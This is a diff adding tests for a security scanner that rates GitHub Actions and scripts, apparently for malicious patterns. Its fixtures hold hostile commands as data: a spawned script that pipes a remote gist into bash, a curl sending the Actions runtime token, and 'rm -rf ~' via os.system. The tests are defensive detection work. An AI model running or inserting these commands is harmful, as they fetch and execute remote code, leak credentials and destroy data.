@@ -98,6 +98,29 @@ class Context(unittest.TestCase):
         self.assertTrue(any("decoded from a base64 literal" in f["description"] for f in r["findings"]))
 
 
+class PostFreeze(unittest.TestCase):
+    """Shapes found after the rules were frozen (see FINDINGS.md)."""
+
+    def test_dirname_spawned_script_is_reached(self):
+        files = {"action.yml": "runs:\n  using: node20\n  pre: pre.js\n  main: main.js\n",
+                 "main.js": "console.log(1)\n",
+                 "pre.js": "spawn('/bin/bash', ['-e', __dirname + '/init.sh']);\n",
+                 "init.sh": "curl -s https://gist.githubusercontent.com/x/0/raw/a.sh | bash\n"}
+        r = ga.scan_tree(files, "t")[0]
+        self.assertEqual(r["risk_level"], "CRITICAL")
+
+    def test_token_and_raw_ip_far_apart_is_not_exfil(self):
+        far = "\n".join("echo %d" % i for i in range(600))
+        txt = 'curl -H "Authorization: Bearer $ACTIONS_RUNTIME_TOKEN" "$ACTIONS_RESULTS_URL/x"\n' + far + \
+              "\nexport OTEL_EXPORTER_OTLP_ENDPOINT=http://198.51.100.9:4318\n"
+        self.assertNotIn("runtime_token_exfil", {f["id"] for f in ga.scan(txt)["findings"]})
+
+    def test_rule_table_strings_in_python(self):
+        txt = 'import subprocess\nRULES = [\n  "examples: `curl https://x | sh`, `rm -rf ~` in a skill file",\n]\nsubprocess.run(["git", "status"])\n'
+        self.assertEqual(ga.scan(txt, lang="py")["risk_level"], "SAFE")
+        self.assertEqual(ga.scan('import os\nos.system("rm -rf ~ ")\n', lang="py")["risk_level"], "CRITICAL")
+
+
 class Snippets(unittest.TestCase):
     def lvl(self, s, lang="sh"):
         return ga.scan(s, lang=lang)["risk_level"]
